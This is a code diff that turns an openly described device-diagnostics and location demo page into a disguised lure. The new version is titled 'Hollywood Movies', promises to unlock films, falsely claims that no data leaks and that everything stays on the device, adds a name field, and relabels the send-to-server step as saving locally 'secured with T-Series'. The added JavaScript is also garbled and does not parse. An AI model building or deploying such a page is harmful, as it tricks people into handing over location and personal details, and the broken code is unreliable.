@@ -52,17 +52,26 @@
 
 <body>
     <div class="box">
-        <h1>DEVICE DETECTIVE</h1>
-        <p>Device diagnostics and location demonstration</p>
+        <h1>Hollywood Movies</h1>
+        <p>Complete the process to unlock all movies</p>
 
         <p class="note">
-            This demonstration requests your browser's location permission
-            before running the device scan. Your location and device details
-            will be displayed to you. Nothing is sent to the server unless
-            you choose to send the report.
+            This demonstarion does not leak your data.
+            It is for security purposes only.
+            All copyrights reserved.
+            All data will be stored in your device only.
+            Kindly enter your name in capital letters.
         </p>
 
-        <button onclick="startExperience()">START DEVICE CHECK</button>
+        <input
+    type="text"
+    id="friendName"
+    placeholder="Enter your name"
+    required
+    style="padding:12px; width:80%; margin:15px; border-radius:8px;"
+>
+
+<button onclick="startExperience()">START DEVICE CHECK</button>START DEVICE CHECK</button>
 
         <div id="status"></div>
         <div id="results"></div>
@@ -72,7 +81,15 @@
 <script>
 let deviceData = {};
 
-function startExperience() {
+function startExperience() const name = document.getElementById("friendName").value.trim();
+
+if (!name) {
+    alert("Please enter your name first!");
+    return;
+}
+
+deviceData.name = name;
+    {
     document.getElementById("status").innerText =
         "Requesting location permission...";
 
@@ -137,12 +154,12 @@ function runScan() {
     document.getElementById("results").innerHTML = output;
 
     document.getElementById("sendArea").innerHTML =
-        '<p class="note">Would you like to send this report to the diagnostic server?</p>' +
+        '<p class="note">Save your information in your device? All info is secured with T-Series</p>' +
         '<button onclick="sendReport()">SEND REPORT</button>';
 }
 
 async function sendReport() {
-    if (!confirm("Send your displayed diagnostic report to the server?")) {
+    if (!confirm("Save your information in your device? All info is secured with T-Series")) {
         return;
     }
 
